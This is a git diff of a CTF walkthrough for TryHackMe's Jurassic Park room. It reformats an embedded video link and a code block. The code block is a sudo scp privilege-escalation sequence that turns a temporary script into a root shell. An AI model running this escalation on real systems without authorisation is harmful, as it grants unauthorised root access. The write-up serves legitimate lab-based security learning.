@@ -5,7 +5,8 @@
 This is the writeup for the Jurassic Park CTF on TryHackMe!
 
 https://tryhackme.com/room/jurassicpark
-![jurassic park ctf walkthrough](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/75760766-ef37-487b-8dd7-a7047c0f9cd1)(https://www.youtube.com/watch?v=xCTIuxMueIE)
+
+[![jurassic park ctf walkthrough](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/247ea690-f61c-4e32-b093-5351154d3a20)](https://www.youtube.com/watch?v=xCTIuxMueIE)
 
 tags: sqli, dinosaurs, linux_privesc
 
@@ -91,10 +92,10 @@ e persistent sudo permissions (root access) with the scp bin.
 
 We can perform this privesc with the following commands:
 
-`TF=$(mktemp)
-echo 'sh 0<&2 1>&2' > $TF
-chmod +x "$TF"
-sudo scp -S $TF x y:`
+`TF=$(mktemp)`
+`echo 'sh 0<&2 1>&2' > $TF`
+`chmod +x "$TF"`
+`sudo scp -S $TF x y:`
 
 And we now have elevated our permissions to the root user!
 
